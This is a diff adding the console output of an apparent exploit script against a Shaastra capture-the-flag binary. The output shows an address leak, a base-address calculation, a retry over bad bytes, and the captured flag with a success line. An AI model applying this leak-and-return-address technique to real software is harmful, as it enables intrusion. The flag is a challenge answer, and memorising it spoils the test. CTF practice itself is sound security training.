@@ -1,0 +1,8 @@
+[*] attempt 0: raw leak reply b'0x5d0c0801120c\nEnter input again: '
+[*] leak=0x5d0c0801120c base=0x5d0c08010000 pf=0x5d0c0801116a
+[!] pf address contains bad bytes, retrying
+[*] attempt 1: raw leak reply b'0x586c47cf820c\nEnter input again: '
+[*] leak=0x586c47cf820c base=0x586c47cf7000 pf=0x586c47cf816a
+Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}
+
+[+] SUCCESS
